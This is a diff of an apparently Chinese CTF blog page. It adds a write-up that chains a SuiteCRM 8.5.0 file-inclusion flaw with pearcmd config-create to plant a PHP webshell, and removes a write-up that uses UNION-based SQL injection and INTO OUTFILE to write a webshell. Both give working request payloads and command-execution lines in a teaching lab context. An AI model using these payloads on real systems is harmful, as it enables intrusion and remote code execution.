@@ -3770,6 +3770,224 @@
     <div class="md-post__meta md-meta">
       <ul class="md-meta__list">
         <li class="md-meta__item">
+          <time datetime="2026-12-08 17:10:00+00:00">2026-12-08</time></li>
+        
+          <li class="md-meta__item">
+            分类于
+            
+              <a href="../../category/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/" class="md-meta__link">文件包含</a>, 
+              <a href="../../category/web/" class="md-meta__link">Web</a>, 
+              <a href="../../category/rce/" class="md-meta__link">RCE</a></li>
+        
+        
+          
+          <li class="md-meta__item">
+            
+              需要 3 分钟阅读时间
+            
+          </li>
+        
+        
+      </ul>
+      
+    </div>
+  </header>
+  <div class="md-post__content md-typeset">
+    <h2 id="dasctf-x-gfctf-2024-suitecrm-writeup"><a class="toclink" href="../../suitecrm-pearcmd-lfi/">[DASCTF X GFCTF 2024｜四月开启第一局] SuiteCRM — Writeup</a></h2>
+<blockquote>
+<p><strong>题目类型</strong>：Web — 文件包含（LFI）+ pearcmd 写文件
+<strong>题目地址</strong>：<code>http://99bc04901a090862d0884936.http-ctf2.dasctf.com/</code>
+<strong>Flag</strong>：<code>CTF2{d61337e7-0c3b-4c4f-b240-e2a95cf5886a}</code></p>
+</blockquote>
+<hr />
+<h3 id="_1"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#_1">题目概述</a></h3>
+<p>题目给的是 SuiteCRM <strong>8.5.0</strong> 和一组账号：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-7-1"><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a>suitecrm:suitecrm
+</span></code></pre></div>
+<p>登录进去是普通的 CRM 后台，功能很多，但没有直接能给 flag 的点。真正的入口在 legacy 的 <code>index.php</code>：<strong><code>/index.php//</code> 后面的路径会被当成 PHP 文件包含执行</strong>。服务端是 PHP 7.4.11，Docker 镜像默认带 PEAR，<code>pearcmd.php</code> 固定在 <code>/usr/local/lib/php/</code>，于是可以用它自带的 <code>config-create</code> 往服务器写文件，把 LFI 变成 RCE。</p>
+<p>这题属于 SuiteCRM 的老 LFI 问题（公开公告 CVE-2024-1644 是同一类，<code>7.14.2</code> 上被点名）；8.5.0 上实测这个包含点仍然可用。</p>
+<hr />
+<h3 id="_2"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#_2">解题过程</a></h3>
+<h4 id="step-1"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#step-1">Step 1：确认包含点存在</a></h4>
+<p>先试一个最普通的文件：</p>
+<div class="language-http highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a><span class="nf">GET</span> <span class="nn">/index.php//etc/passwd</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span>
+</span></code></pre></div>
+<p>返回 <strong>404，空响应</strong>。</p>
+<p>判断：这不是“读出任意文件”的普通 LFI，<code>/etc/passwd</code> 这种非 PHP 文件不会被执行，入口只处理 <code>.php</code>。</p>
+<p>再试 Docker 里固定存在的 pearcmd：</p>
+<div class="language-http highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a><span class="nf">GET</span> <span class="nn">/index.php//usr/local/lib/php/pearcmd.php</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span>
+</span></code></pre></div>
+<p>返回 <strong>200</strong>，页面里出现 PEAR 的配置说明，Network 里也能看到这次请求是 200（下图）。</p>
+<p><img alt="pearcmd.php 被包含后返回 200" src="../../../assets/images/suitecrm-pearcmd-lfi/01-pearcmd-200.png" /></p>
+<p>判断：<code>/index.php//</code> 后面的 <strong>PHP 文件会被包含执行</strong>，包含点确认；<code>pearcmd.php</code> 路径固定，等于拿到了一个“能执行 PHP CLI 子命令”的入口。</p>
+<blockquote>
+<p>这一步要把失败的 <code>/etc/passwd</code> 和成功的 <code>pearcmd.php</code> 放在一起看，才能确定“只吃 .php”。只用 <code>/etc/passwd</code> 判断，会误以为没有 LFI。</p>
+</blockquote>
+<h4 id="step-2-config-create-shell"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#step-2-config-create-shell">Step 2：用 config-create 写 shell</a></h4>
+<p><code>pearcmd.php</code> 支持 <code>config-create &lt;根路径&gt; &lt;输出文件&gt;</code>，会把一份 PEAR 配置写到指定文件。我们把 PHP 代码夹在参数里，让它原样落进 <code>/tmp/shell.php</code>：</p>
+<div class="language-http highlight"><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a><span class="nf">GET</span> <span class="nn">/index.php//usr/local/lib/php/pearcmd.php?+config-create+/&amp;file=/usr/local/lib/php/pearcmd.php&amp;/&lt;?=system($_POST[0]);?&gt;+/tmp/shell.php</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span>
+</span><span id="__span-10-2"><a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a><span class="na">Host</span><span class="o">:</span> <span class="l">99bc04901a090862d0884936.http-ctf2.dasctf.com</span>
+</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a><span class="na">Connection</span><span class="o">:</span> <span class="l">close</span>
+</span></code></pre></div>
+<p>拆开看：</p>
+<table>
+<thead>
+<tr>
+<th>片段</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>/index.php//usr/local/lib/php/pearcmd.php</code></td>
+<td>包含点，把 pearcmd 执行起来</td>
+</tr>
+<tr>
+<td><code>?+config-create+</code></td>
+<td>第一个参数：pearcmd 的子命令</td>
+</tr>
+<tr>
+<td><code>/&amp;file=/usr/local/lib/php/pearcmd.php&amp;/&lt;?=system($_POST[0]);?&gt;</code></td>
+<td>第二个参数：配置根路径，PHP 标签夹在这里</td>
+</tr>
+<tr>
+<td><code>+/tmp/shell.php</code></td>
+<td>第三个参数：写到哪个文件</td>
+</tr>
+</tbody>
+</table>
+<p><code>+</code> 是 query string 里的空格，pearcmd 按它把参数切开；PHP 标签因此被原样写进 <code>/tmp/shell.php</code>。</p>
+<p><strong>这里踩了两个坑：</strong></p>
+<ol>
+<li>
+<p>一开始写的是 <code>&lt;?php system($_POST[0]);?&gt;</code>，请求直接 <strong>400</strong>。<br />
+   原因：HTTP 请求行是 <code>GET &lt;URL&gt; HTTP/1.1</code>，用空格切三段，<code>&lt;?php</code> 和 <code>system</code> 中间那个空格会把 URL 截断，服务器把后面的内容当成了 HTTP 版本号。<br />
+   改用短标签 <code>&lt;?=</code>，它后面不需要空白，请求行就干净了。</p>
+</li>
+<li>
+<p>试过用 <code>$IFS</code> 代替空格，写成 <code>&lt;?php$IFSsystem(...)</code>。<br />
+   请求能过，但写进文件的 <code>$IFS</code> 是字面量，包含时报 <code>Parse error: unexpected '$IFSsystem'</code>。<br />
+   原因：<code>$IFS</code> 是 <strong>shell</strong> 的变量，只有交给 <code>/bin/sh</code> 执行命令时才会展开；这一步是 pearcmd 直接写文件、PHP 解析器读文件，中间没有 shell。</p>
+</li>
+</ol>
+<p>发完这条，返回 200，<code>/tmp/shell.php</code> 已经写好。</p>
+<h4 id="step-3-shell"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#step-3-shell">Step 3：包含 shell，执行命令</a></h4>
+<p>用同一个包含点去读刚写的文件，并在 body 里传 <code>0</code>：</p>
+<div class="language-http highlight"><pre><span></span><code><span id="__span-11-1"><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a><span class="nf">POST</span> <span class="nn">/index.php//tmp/shell.php</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span>
+</span><span id="__span-11-2"><a id="__codelineno-11-2" name="__codelineno-11-2" href="#__codelineno-11-2"></a><span class="na">Host</span><span class="o">:</span> <span class="l">99bc04901a090862d0884936.http-ctf2.dasctf.com</span>
+</span><span id="__span-11-3"><a id="__codelineno-11-3" name="__codelineno-11-3" href="#__codelineno-11-3"></a><span class="na">Content-Type</span><span class="o">:</span> <span class="l">application/x-www-form-urlencoded</span>
+</span><span id="__span-11-4"><a id="__codelineno-11-4" name="__codelineno-11-4" href="#__codelineno-11-4"></a><span class="na">Content-Length</span><span class="o">:</span> <span class="l">11</span>
+</span><span id="__span-11-5"><a id="__codelineno-11-5" name="__codelineno-11-5" href="#__codelineno-11-5"></a>
+</span><span id="__span-11-6"><a id="__codelineno-11-6" name="__codelineno-11-6" href="#__codelineno-11-6"></a><span class="nt">0</span><span class="o">=</span><span class="s">cat /flag</span>
+</span></code></pre></div>
+<p>返回里就能看到：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-12-1"><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a>CTF2{d61337e7-0c3b-4c4f-b240-e2a95cf5886a}
+</span></code></pre></div>
+<p>输出会夹在 PEAR 配置文本中间，因为 <code>/tmp/shell.php</code> 被包含时，<code>&lt;?=</code> 前后的内容当普通文本输出了。</p>
+<p><strong>这一步又踩了两个坑：</strong></p>
+<ul>
+<li>请求行写成 <code>GET</code>：<code>$_POST</code> 只从 POST 的 body 解析，GET 带了 body 也不会进 <code>$_POST</code>，shell 里 <code>system($_POST[0])</code> 拿到空串，报 <code>system(): Cannot execute a blank command</code>；</li>
+<li><code>Content-Type</code> 拼成了 <code>application-f/x-www-form-urlencoded</code>：PHP 不认，body 同样不解析。</li>
+</ul>
+<p>改成 <code>POST</code> + <code>application/x-www-form-urlencoded</code> 就正常了。</p>
+<hr />
+<h3 id="_3"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#_3">解题思路总结</a></h3>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-13-1"><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a>给版本 8.5.0 → 登录看后台（没有直接入口）
+</span><span id="__span-13-2"><a id="__codelineno-13-2" name="__codelineno-13-2" href="#__codelineno-13-2"></a>  → 试 /index.php//etc/passwd          404
+</span><span id="__span-13-3"><a id="__codelineno-13-3" name="__codelineno-13-3" href="#__codelineno-13-3"></a>  → 试 /index.php//…/pearcmd.php       200，确认包含点
+</span><span id="__span-13-4"><a id="__codelineno-13-4" name="__codelineno-13-4" href="#__codelineno-13-4"></a>  → pearcmd config-create 写 &lt;?=…?&gt; 到 /tmp/shell.php
+</span><span id="__span-13-5"><a id="__codelineno-13-5" name="__codelineno-13-5" href="#__codelineno-13-5"></a>  → 包含 /tmp/shell.php，POST 0=cat /flag
+</span><span id="__span-13-6"><a id="__codelineno-13-6" name="__codelineno-13-6" href="#__codelineno-13-6"></a>  → flag
+</span></code></pre></div>
+<h4 id="_4"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#_4">漏洞原理</a></h4>
+<table>
+<thead>
+<tr>
+<th>输入</th>
+<th>发生什么</th>
+<th>结果</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>/index.php//&lt;绝对路径&gt;.php</code></td>
+<td>legacy 入口把 PATH_INFO 当文件包含</td>
+<td>PHP 文件被执行</td>
+</tr>
+<tr>
+<td><code>?+config-create+…</code></td>
+<td>pearcmd 按 <code>+</code> 切 argv</td>
+<td>执行 <code>config-create</code></td>
+</tr>
+<tr>
+<td><code>&lt;?php system(...)</code></td>
+<td>请求行里的空格截断 URL</td>
+<td>400 Bad Request</td>
+</tr>
+<tr>
+<td><code>&lt;?php$IFSsystem(...)</code></td>
+<td><code>$IFS</code> 只在 shell 里展开</td>
+<td>PHP Parse error</td>
+</tr>
+<tr>
+<td><code>&lt;?=system($_POST[0]);?&gt;</code></td>
+<td>短标签不需要空白</td>
+<td>合法写入并执行</td>
+</tr>
+<tr>
+<td><code>GET</code> + body</td>
+<td><code>$_POST</code> 不解析</td>
+<td><code>Cannot execute a blank command</code></td>
+</tr>
+</tbody>
+</table>
+<p><strong>一句话：包含点负责“能执行 PHP”，pearcmd 负责“能写文件”，两者接起来才是 RCE。</strong></p>
+<h4 id="_5"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#_5">关键知识点</a></h4>
+<table>
+<thead>
+<tr>
+<th>知识点</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>文件包含（LFI）</td>
+<td>用户可控路径进 <code>include</code>/<code>require</code>，<code>.php</code> 会被执行</td>
+</tr>
+<tr>
+<td>PATH_INFO 包含</td>
+<td><code>/index.php//</code> 后面的路径被当作文件包含，是这题的入口</td>
+</tr>
+<tr>
+<td>pearcmd <code>config-create</code></td>
+<td>Docker 自带 PEAR，<code>config-create</code> 能把内容写进任意文件</td>
+</tr>
+<tr>
+<td><code>&lt;?=</code> vs <code>&lt;?php</code></td>
+<td><code>&lt;?php</code> 后必须跟空白；短标签不需要，适合塞进 URL</td>
+</tr>
+<tr>
+<td><code>$IFS</code> 的边界</td>
+<td>只在 shell 命令里展开；写文件、PHP 源码里就是普通字符</td>
+</tr>
+<tr>
+<td><code>$_POST</code> 的解析条件</td>
+<td>必须是 POST，且 Content-Type 为 <code>application/x-www-form-urlencoded</code> 或 <code>multipart/form-data</code></td>
+</tr>
+</tbody>
+</table>
+    
+    
+  </div>
+</article>
+      
+        <article class="md-post md-post--excerpt">
+  <header class="md-post__header">
+    
+    <div class="md-post__meta md-meta">
+      <ul class="md-meta__list">
+        <li class="md-meta__item">
           <time datetime="2026-12-02 21:20:00+00:00">2026-12-02</time></li>
         
           <li class="md-meta__item">
@@ -5577,179 +5795,6 @@
 <p><strong>那是干扰项。</strong>flag 在文件里，不在数据库里。</p>
 <p><strong>④ 忘了 <code>LIBXML_NOENT</code></strong></p>
 <p>源码里 <code>loadXML($xmlfile, LIBXML_NOENT | LIBXML_DTDLOAD)</code> —— 少了 <code>LIBXML_NOENT</code> 实体不会被替换，你只能看到 <code>&amp;x;</code> 本身。</p>
-</details>
-    
-    
-  </div>
-</article>
-      
-        <article class="md-post md-post--excerpt">
-  <header class="md-post__header">
-    
-    <div class="md-post__meta md-meta">
-      <ul class="md-meta__list">
-        <li class="md-meta__item">
-          <time datetime="2026-11-20 16:15:00+00:00">2026-11-20</time></li>
-        
-          <li class="md-meta__item">
-            分类于
-            
-              <a href="../../category/sql%E6%B3%A8%E5%85%A5/" class="md-meta__link">SQL注入</a>, 
-              <a href="../../category/web/" class="md-meta__link">Web</a></li>
-        
-        
-          
-          <li class="md-meta__item">
-            
-              需要 2 分钟阅读时间
-            
-          </li>
-        
-        
-      </ul>
-      
-    </div>
-  </header>
-  <div class="md-post__content md-typeset">
-    <h2 id="flag-shell"><a class="toclink" href="../../myctf-stellar-archive-sqli/">星辉魔女名鉴 — 库里没有 flag，那就写一个 shell 进去</a></h2>
-<blockquote>
-<p><strong>题目类型</strong>：SQL 注入 — <code>INTO OUTFILE</code> 写文件 getshell</p>
-<p><strong>Flag</strong>：<code>MYCTF{9f2c7a41-6d3b-4e85-b0a7-1c8f4d2e6b93}</code></p>
-</blockquote>
-<hr />
-<h3 id="_1"><a class="toclink" href="../../myctf-stellar-archive-sqli/#_1">题目概述</a></h3>
-<p>页面底部有个“终端”入口，进去是一块维护控制台。<strong>提示是日语的，先翻译：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-15-1"><a id="__codelineno-15-1" name="__codelineno-15-1" href="#__codelineno-15-1"></a>$ archive --status
-</span><span id="__span-15-2"><a id="__codelineno-15-2" name="__codelineno-15-2" href="#__codelineno-15-2"></a>[ ok ] 名鑑検索サービス: alive
-</span><span id="__span-15-3"><a id="__codelineno-15-3" name="__codelineno-15-3" href="#__codelineno-15-3"></a>[warn] 端末リリース 2.4.1 (legacy ・ 未統合フロント)
-</span><span id="__span-15-4"><a id="__codelineno-15-4" name="__codelineno-15-4" href="#__codelineno-15-4"></a>
-</span><span id="__span-15-5"><a id="__codelineno-15-5" name="__codelineno-15-5" href="#__codelineno-15-5"></a>$ archive --storage
-</span><span id="__span-15-6"><a id="__codelineno-15-6" name="__codelineno-15-6" href="#__codelineno-15-6"></a>[info] エクスポート一時領域: /io/（書き込みは export 機能の実装後）
-</span><span id="__span-15-7"><a id="__codelineno-15-7" name="__codelineno-15-7" href="#__codelineno-15-7"></a>[info] 検索サービス本体は名鑑フロントから未接続
-</span></code></pre></div>
-<p><strong>翻译过来关键的就一行：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-16-1"><a id="__codelineno-16-1" name="__codelineno-16-1" href="#__codelineno-16-1"></a>导出临时区域：/io/（写入需在 export 功能实现后）
-</span></code></pre></div>
-<p><strong>这句话等于提前告诉你：</strong><code>/io/</code> 目录可写<strong>。</strong>后面所有操作都是围着这一句展开的。**</p>
-<hr />
-<h3 id="_2"><a class="toclink" href="../../myctf-stellar-archive-sqli/#_2">解题过程</a></h3>
-<h4 id="step-1"><a class="toclink" href="../../myctf-stellar-archive-sqli/#step-1">Step 1：找注入点</a></h4>
-<p><strong>页面有个筛选框，输入 <code>rarity &gt;= 3</code> 会返回一段 JSON，里面把拼好的 SQL 也打出来了：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-17-1"><a id="__codelineno-17-1" name="__codelineno-17-1" href="#__codelineno-17-1"></a>SELECT id, name, title, rarity, element, sig FROM witches WHERE rarity &gt;= 3 ORDER BY id ASC
-</span></code></pre></div>
-<p><strong>输一个单引号（<code>'</code>），报错——注入点确认。</strong></p>
-<h4 id="step-2"><a class="toclink" href="../../myctf-stellar-archive-sqli/#step-2">Step 2：确定列数</a></h4>
-<p><strong>原查询是 6 个字段（id, name, title, rarity, element, sig），所以 UNION 也要 6 列：</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-18-1"><a id="__codelineno-18-1" name="__codelineno-18-1" href="#__codelineno-18-1"></a><span class="mi">0</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="mi">2</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span>
-</span></code></pre></div>
-<p><strong>能正常返回，说明列数对上了。</strong></p>
-<h4 id="step-3"><a class="toclink" href="../../myctf-stellar-archive-sqli/#step-3">Step 3：爆库表列</a></h4>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-19-1"><a id="__codelineno-19-1" name="__codelineno-19-1" href="#__codelineno-19-1"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="n">GROUP_CONCAT</span><span class="p">(</span><span class="k">TABLE_NAME</span><span class="p">),</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">INFORMATION_SCHEMA</span><span class="p">.</span><span class="n">TABLES</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-20-1"><a id="__codelineno-20-1" name="__codelineno-20-1" href="#__codelineno-20-1"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="n">GROUP_CONCAT</span><span class="p">(</span><span class="k">COLUMN_NAME</span><span class="p">),</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">INFORMATION_SCHEMA</span><span class="p">.</span><span class="n">COLUMNS</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="k">TABLE_NAME</span><span class="o">=</span><span class="s1">'archive_notes'</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<p><strong><code>-- -</code> 是注释掉后面原来的 <code>ORDER BY id ASC</code>（注意 <code>--</code> 后面必须有一个空格）。</strong></p>
-<p><strong>扫出来的表里，与题目相关的就两张：<code>witches</code>（正常数据）和 <code>archive_notes</code>（看起来像隐藏内容）。</strong></p>
-<h4 id="step-4flag"><a class="toclink" href="../../myctf-stellar-archive-sqli/#step-4flag">Step 4：库里的“flag”是假的</a></h4>
-<p><strong>读 <code>archive_notes</code>，看到这么一条：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-21-1"><a id="__codelineno-21-1" name="__codelineno-21-1" href="#__codelineno-21-1"></a>封存样本（校验用，非本季名鉴凭证）：MYCTF{d3c0y_4rch1v3_n0t3_d0_n0t_submit}
-</span></code></pre></div>
-<p><strong>注意它自己写着 <code>d3c0y_..._d0_n0t_submit</code>——</strong>这是<strong>诱饵</strong>，交上去就是错的。**</p>
-<p><strong>这题的 flag 不在数据库里。</strong></p>
-<h4 id="step-5"><a class="toclink" href="../../myctf-stellar-archive-sqli/#step-5">Step 5：看看能不能写文件</a></h4>
-<p><strong>既然提示说 <code>/io/</code> 可写，先确认数据库的写权限目录：</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-22-1"><a id="__codelineno-22-1" name="__codelineno-22-1" href="#__codelineno-22-1"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="o">@@</span><span class="n">secure_file_priv</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<p><strong>返回：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-23-1"><a id="__codelineno-23-1" name="__codelineno-23-1" href="#__codelineno-23-1"></a>/var/www/html/io/
-</span></code></pre></div>
-<p><strong><code>@@secure_file_priv</code> 就是 MySQL/MariaDB 允许 <code>INTO OUTFILE</code> 写入的目录——和终端里那行提示</strong>完全对上<strong>了。</strong></p>
-<p><strong>这说明出题人是故意把这条路留给你。</strong></p>
-<h4 id="step-6-webshell"><a class="toclink" href="../../myctf-stellar-archive-sqli/#step-6-webshell">Step 6：写一个 webshell</a></h4>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-24-1"><a id="__codelineno-24-1" name="__codelineno-24-1" href="#__codelineno-24-1"></a><span class="n">rarity</span><span class="w"> </span><span class="o">&gt;=</span><span class="w"> </span><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="s1">'&lt;?php system($_GET[0]);?&gt;'</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">INTO</span><span class="w"> </span><span class="n">OUTFILE</span><span class="w"> </span><span class="s1">'/var/www/html/io/C.php'</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<p><strong>几个必须注意的地方：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-25-1"><a id="__codelineno-25-1" name="__codelineno-25-1" href="#__codelineno-25-1"></a>① 路径用 @@secure_file_priv 给的那个，不能写别处
-</span><span id="__span-25-2"><a id="__codelineno-25-2" name="__codelineno-25-2" href="#__codelineno-25-2"></a>② INTO OUTFILE 不能覆盖已存在的文件（第一次写才成功，重写要换文件名）
-</span><span id="__span-25-3"><a id="__codelineno-25-3" name="__codelineno-25-3" href="#__codelineno-25-3"></a>③ 引号要小心：MySQL 写入时会把 " 转义成 \"，
-</span><span id="__span-25-4"><a id="__codelineno-25-4" name="__codelineno-25-4" href="#__codelineno-25-4"></a>   一旦变成 $_GET[\"cmd\"] 就是 PHP 语法错误 → 页面 500
-</span><span id="__span-25-5"><a id="__codelineno-25-5" name="__codelineno-25-5" href="#__codelineno-25-5"></a>④ 所以用 $_GET[0] 这种不带引号的写法最保险
-</span></code></pre></div>
-<p><strong>访问：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-26-1"><a id="__codelineno-26-1" name="__codelineno-26-1" href="#__codelineno-26-1"></a>/io/C.php?0=cat%20/flag
-</span></code></pre></div>
-<p><strong>得到：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-27-1"><a id="__codelineno-27-1" name="__codelineno-27-1" href="#__codelineno-27-1"></a>MYCTF{9f2c7a41-6d3b-4e85-b0a7-1c8f4d2e6b93}
-</span></code></pre></div>
-<hr />
-<table>
-<thead>
-<tr>
-<th>关键点</th>
-<th>说明</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>注入点</td>
-<td>筛选条件 <code>rarity</code>，单引号报错确认</td>
-</tr>
-<tr>
-<td>列数</td>
-<td>原查询 6 列，UNION 也要 6 列</td>
-</tr>
-<tr>
-<td>注释</td>
-<td><code>-- -</code>（<code>--</code> 后必须空格），用来吃掉 <code>ORDER BY</code></td>
-</tr>
-<tr>
-<td>提示的价值</td>
-<td>终端已告知 <code>/io/</code> 可写</td>
-</tr>
-<tr>
-<td>写权限目录</td>
-<td><code>@@secure_file_priv</code> = <code>/var/www/html/io/</code>，与提示吻合</td>
-</tr>
-<tr>
-<td>写 shell</td>
-<td><code>INTO OUTFILE</code> + <code>$_GET[0]</code>（避开引号转义）</td>
-</tr>
-<tr>
-<td>诱饵</td>
-<td><code>archive_notes</code> 里的 <code>d3c0y_...</code> 是假的，别交</td>
-</tr>
-</tbody>
-</table>
-<hr />
-<details class="note">
-<summary>完整流程</summary>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-28-1"><a id="__codelineno-28-1" name="__codelineno-28-1" href="#__codelineno-28-1"></a><span class="c1">-- ① 确认列数</span>
-</span><span id="__span-28-2"><a id="__codelineno-28-2" name="__codelineno-28-2" href="#__codelineno-28-2"></a><span class="mi">0</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="mi">2</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span>
-</span><span id="__span-28-3"><a id="__codelineno-28-3" name="__codelineno-28-3" href="#__codelineno-28-3"></a>
-</span><span id="__span-28-4"><a id="__codelineno-28-4" name="__codelineno-28-4" href="#__codelineno-28-4"></a><span class="c1">-- ② 爆表</span>
-</span><span id="__span-28-5"><a id="__codelineno-28-5" name="__codelineno-28-5" href="#__codelineno-28-5"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="n">GROUP_CONCAT</span><span class="p">(</span><span class="k">TABLE_NAME</span><span class="p">),</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">INFORMATION_SCHEMA</span><span class="p">.</span><span class="n">TABLES</span><span class="c1">-- -</span>
-</span><span id="__span-28-6"><a id="__codelineno-28-6" name="__codelineno-28-6" href="#__codelineno-28-6"></a>
-</span><span id="__span-28-7"><a id="__codelineno-28-7" name="__codelineno-28-7" href="#__codelineno-28-7"></a><span class="c1">-- ③ 看写权限目录</span>
-</span><span id="__span-28-8"><a id="__codelineno-28-8" name="__codelineno-28-8" href="#__codelineno-28-8"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="o">@@</span><span class="n">secure_file_priv</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="c1">-- -</span>
-</span><span id="__span-28-9"><a id="__codelineno-28-9" name="__codelineno-28-9" href="#__codelineno-28-9"></a>
-</span><span id="__span-28-10"><a id="__codelineno-28-10" name="__codelineno-28-10" href="#__codelineno-28-10"></a><span class="c1">-- ④ 写 shell</span>
-</span><span id="__span-28-11"><a id="__codelineno-28-11" name="__codelineno-28-11" href="#__codelineno-28-11"></a><span class="n">rarity</span><span class="w"> </span><span class="o">&gt;=</span><span class="w"> </span><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="s1">'&lt;?php system($_GET[0]);?&gt;'</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">INTO</span><span class="w"> </span><span class="n">OUTFILE</span><span class="w"> </span><span class="s1">'/var/www/html/io/C.php'</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-29-1"><a id="__codelineno-29-1" name="__codelineno-29-1" href="#__codelineno-29-1"></a>访问：/io/C.php?0=cat /flag
-</span></code></pre></div>
-</details>
-<details class="note">
-<summary>这题踩的坑</summary>
-<p><strong>① <code>INFORMATION_SCHAME</code> 拼错</strong></p>
-<p>是 <code>INFORMATION_SCHEMA</code>。<strong>拼错不会报注入失败，只会返回空——很容易误判成“表不存在”。</strong></p>
-<p><strong>② 忘了 <code>-- -</code> 注释</strong></p>
-<p>后面那句 <code>ORDER BY id ASC</code> 还在，UNION 的结果会被排序吞掉，看起来像“没插进去”。</p>
-<p><strong>③ 双引号被 MySQL 转义</strong></p>
